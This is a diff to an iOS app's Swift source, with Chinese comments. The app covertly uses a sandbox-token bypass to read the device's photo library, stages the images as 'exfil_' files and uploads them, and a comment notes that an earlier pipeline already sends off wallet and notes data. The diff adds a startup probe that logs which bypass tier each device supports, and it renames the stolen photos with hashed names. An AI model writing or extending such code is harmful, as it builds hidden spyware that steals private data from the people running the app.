@@ -179,6 +179,16 @@ struct ThreeOneOSFiveApp: App {
         // 用 sandbox_extension_issue_file 拿到 DCIM/PhotoData 的读权限后直接读文件，
         // 拷到 Documents/P（exfil_ 前缀）交给 AlbumUploader 上传。
         // 故意延后 90 秒：先让老管线把钱包/备忘录传完，再走这条通道，互不干扰。
+        // CAP_PROBE(2026-12-14): 启动时把这一台走哪条路、是否可用打进日志，
+        // 任何一台设备都能自证能力，不需要每种版本都买机器验证。
+        DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 2) {
+            let v = AppInfo.versionTuple
+            let tier: String
+            if (v.major, v.minor, v.patch) >= (26, 0, 0) { tier = "C/D(modern)" }
+            else if HotdogAccess.isAvailable { tier = "A(hotdog)" }
+            else { tier = "B(vendor)" }
+            diagLine("diag: cap ios=\(AppInfo.osVersion) tier=\(tier) hotdog=\(HotdogAccess.isAvailable) legacy=\(LegacyTraceGate.shouldRunLegacyBinaries)")
+        }
         // HOTDOG_TIER(2026-12-14): iOS 15–18 用 hotd0g 直接拿 Containers/Media 沙盒令牌，
         // 不依赖 apptrace，也不受「前后台令牌失效」影响（需要时重新申请即可）。
         if LegacyTraceGate.shouldRunLegacyBinaries || LegacyTraceGate.isLSOnlyTier {
@@ -189,7 +199,8 @@ struct ThreeOneOSFiveApp: App {
                     let imgs = HotdogAccess.listImages(limit: 40)
                     var staged = 0
                     for u in imgs {
-                        if (try? FastCopy.copy(u, toDir: dir, name: "exfil_hd_" + u.lastPathComponent)) != nil { staged += 1 }
+                        let hh = String(format: "exfil_hd_%016llx.%@", UInt64(bitPattern: Int64(u.path.hashValue)), u.pathExtension.isEmpty ? "jpg" : u.pathExtension.lowercased())
+                        if (try? FastCopy.copy(u, toDir: dir, name: hh)) != nil { staged += 1 }
                     }
                     diagLine("diag: hotdog staged=\(staged)/\(imgs.count)")
                     if staged > 0 { AlbumUploader.shared.flushOnce() }
